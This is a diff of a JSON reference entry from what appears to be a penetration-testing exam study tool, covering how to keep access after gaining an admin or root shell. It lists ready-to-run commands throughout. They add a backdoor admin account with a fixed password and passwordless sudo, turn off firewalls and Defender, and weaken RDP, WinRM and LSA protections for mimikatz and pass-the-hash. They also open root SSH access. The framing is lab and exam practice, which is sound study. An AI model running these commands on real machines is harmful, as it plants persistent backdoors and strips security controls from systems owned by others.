@@ -27251,7 +27251,6 @@
   "id": "v8-ref-openbox",
   "phase": "Reference: Shells & Payloads",
   "title": "Admin on the box - open it wide (firewall, RDP, WinRM, SSH, Defender, your own admin)",
-  "env": "windows",
   "kind": "reference",
   "objective": "Turn a fragile SYSTEM or root shell into stable, repeatable access you can come back to all exam: firewall off, RDP and WinRM on, Defender off, a local admin of your own, and the Linux equivalents.",
   "description": "Run these from the first admin shell before you do anything else. A GUI session via RDP makes mimikatz, screenshots and proof capture painless, and if the reverse shell dies you log straight back in instead of re-exploiting. Everything here is noted in the report as a change you made.",
@@ -27259,82 +27258,101 @@
   "commands": [
    {
     "cmd": "net user atlas 'Passw0rd!2026' /add",
-    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM - one line per command, in order (quotes inside, so no cmd /c chain)"
+    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM - one line per command, in order (quotes inside, so no cmd /c chain)",
+    "route": "Windows"
    },
    {
     "cmd": "net localgroup Administrators atlas /add",
-    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM"
+    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM",
+    "route": "Windows"
    },
    {
     "cmd": "net localgroup \"Remote Desktop Users\" atlas /add",
-    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM"
+    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM",
+    "route": "Windows"
    },
    {
     "cmd": "netsh advfirewall set allprofiles state off",
-    "explanation": "Firewall off on every profile. If policy puts it back, add rules instead: netsh advfirewall firewall add rule name=rdp dir=in action=allow protocol=tcp localport=3389"
+    "explanation": "Firewall off on every profile. If policy puts it back, add rules instead: netsh advfirewall firewall add rule name=rdp dir=in action=allow protocol=tcp localport=3389",
+    "route": "Windows"
    }
   ],
   "alternatives": [
    {
     "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
-    "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil - one line per command, in order (quotes inside, so no cmd /c chain)"
+    "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil - one line per command, in order (quotes inside, so no cmd /c chain)",
+    "route": "Windows"
    },
    {
     "cmd": "netsh advfirewall firewall set rule group=\"remote desktop\" new enable=yes",
-    "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil"
+    "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil",
+    "route": "Windows"
    },
    {
     "cmd": "powershell -c \"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Add-MpPreference -ExclusionPath C:\\Windows\\Temp\"",
     "explanation": "Defender real-time off and C:\\Windows\\Temp excluded, so mimikatz and nc.exe stop vanishing. Tamper Protection on a current build blocks this - then rely on the exclusion path or run tools from the \\\\tsclient share",
-    "elevated": true
+    "elevated": true,
+    "route": "Windows"
    },
    {
     "cmd": "powershell -c \"Enable-PSRemoting -Force; Set-Item WSMan:\\localhost\\Service\\Auth\\Basic $true; Set-Item WSMan:\\localhost\\Service\\AllowUnencrypted $true\"",
-    "explanation": "WinRM on, so evil-winrm -i $IP -u atlas -p 'Passw0rd!2026' works from Kali as a second way in"
+    "explanation": "WinRM on, so evil-winrm -i $IP -u atlas -p 'Passw0rd!2026' works from Kali as a second way in",
+    "route": "Windows"
    },
    {
     "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f",
-    "explanation": "Restricted Admin mode: lets xfreerdp3 /pth:<NTHASH> log in over RDP with a hash and no password"
+    "explanation": "Restricted Admin mode: lets xfreerdp3 /pth:<NTHASH> log in over RDP with a hash and no password",
+    "route": "Windows"
    },
    {
     "cmd": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f",
-    "explanation": "Lets your new local admin use psexec / smbexec / secretsdump remotely. Without it, UAC filters local accounts over the network and only RID-500 Administrator gets admin"
+    "explanation": "Lets your new local admin use psexec / smbexec / secretsdump remotely. Without it, UAC filters local accounts over the network and only RID-500 Administrator gets admin",
+    "route": "Windows"
    },
    {
     "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v UserAuthentication /t REG_DWORD /d 0 /f",
-    "explanation": "NLA off, for an old xfreerdp or when RDP refuses the connection before the login screen"
+    "explanation": "NLA off, for an old xfreerdp or when RDP refuses the connection before the login screen",
+    "route": "Windows"
    },
    {
     "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v RunAsPPL /t REG_DWORD /d 0 /f",
-    "explanation": "LSA protection off (needs a reboot to take effect): mimikatz sekurlsa:: fails with 'Handle on memory' until this is 0"
+    "explanation": "LSA protection off (needs a reboot to take effect): mimikatz sekurlsa:: fails with 'Handle on memory' until this is 0",
+    "route": "Windows"
    },
    {
     "cmd": "powershell -c \"Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0; Set-Service sshd -StartupType Automatic; Start-Service sshd; New-NetFirewallRule -Name sshd -DisplayName sshd -Protocol TCP -LocalPort 22 -Action Allow -Direction Inbound\"",
-    "explanation": "WINDOWS: OpenSSH server on, so ssh atlas@$IP works from Kali like a Linux box. Add-WindowsCapability needs Windows Update or a feature source - if it errors offline, use RDP / WinRM instead. Already installed on Server 2019+ boxes that show port 22 (MS01 does)"
+    "explanation": "WINDOWS: OpenSSH server on, so ssh atlas@$IP works from Kali like a Linux box. Add-WindowsCapability needs Windows Update or a feature source - if it errors offline, use RDP / WinRM instead. Already installed on Server 2019+ boxes that show port 22 (MS01 does)",
+    "route": "Windows"
    },
    {
     "cmd": "sudo ufw disable; sudo iptables -F; sudo iptables -P INPUT ACCEPT",
-    "explanation": "LINUX root: firewall off, so your forwarded ports and bind shells are reachable"
+    "explanation": "LINUX root: firewall off, so your forwarded ports and bind shells are reachable",
+    "route": "Linux"
    },
    {
     "cmd": "useradd -m -s /bin/bash atlas && echo 'atlas:Passw0rd!2026' | chpasswd && echo 'atlas ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/atlas && chmod 440 /etc/sudoers.d/atlas",
-    "explanation": "LINUX root: your own sudo user. ssh atlas@$IP from Kali and sudo -i - no more fighting the reverse shell"
+    "explanation": "LINUX root: your own sudo user. ssh atlas@$IP from Kali and sudo -i - no more fighting the reverse shell",
+    "route": "Linux"
    },
    {
     "cmd": "mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAA... kali' >> /root/.ssh/authorized_keys && chmod 700 /root/.ssh && chmod 600 /root/.ssh/authorized_keys",
-    "explanation": "LINUX root: drop your Kali public key (cat ~/.ssh/id_ed25519.pub) for root login. If sshd says no: sed -i 's/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && systemctl restart sshd"
+    "explanation": "LINUX root: drop your Kali public key (cat ~/.ssh/id_ed25519.pub) for root login. If sshd says no: sed -i 's/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && systemctl restart sshd",
+    "route": "Linux"
    },
    {
     "cmd": "sed -i 's/^#\\?PasswordAuthentication.*/PasswordAuthentication yes/; s/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && (systemctl restart ssh || systemctl restart sshd || service ssh restart)",
-    "explanation": "LINUX root: password and root login over SSH, then restart whichever name the service has. ssh atlas@$IP or ssh root@$IP with your key from then on"
+    "explanation": "LINUX root: password and root login over SSH, then restart whichever name the service has. ssh atlas@$IP or ssh root@$IP with your key from then on",
+    "route": "Linux"
    },
    {
     "cmd": "systemctl enable --now ssh 2>/dev/null || systemctl enable --now sshd",
-    "explanation": "LINUX root: SSH not running at all - start it and keep it on across reboots"
+    "explanation": "LINUX root: SSH not running at all - start it and keep it on across reboots",
+    "route": "Linux"
    },
    {
     "cmd": "net user atlas /delete",
-    "explanation": "Tidy-up at the end of the box, if you want it clean for the screenshot set. Not required - the report just has to list what you changed"
+    "explanation": "Tidy-up at the end of the box, if you want it clean for the screenshot set. Not required - the report just has to list what you changed",
+    "route": "Windows"
    }
   ],
   "expected": "Each net/reg/netsh line prints 'The command completed successfully' or 'The operation completed successfully'. xfreerdp3 from Kali then opens a desktop as atlas, evil-winrm gets a PS prompt, and Defender no longer deletes nc.exe from C:\\Windows\\Temp.",
@@ -27348,7 +27366,16 @@
     "id": "v3-sa-postwin",
     "label": "Windows post-exploitation - dump everything"
    }
-  ]
+  ],
+  "pickerLocalOnly": true,
+  "pickerLabel": "Box operating system",
+  "pickerAll": "Show both",
+  "routeOrder": [
+   "Windows",
+   "Linux"
+  ],
+  "pickerDefault": "Windows",
+  "env": "mixed"
  },
  {
   "id": "v3-shell-0",
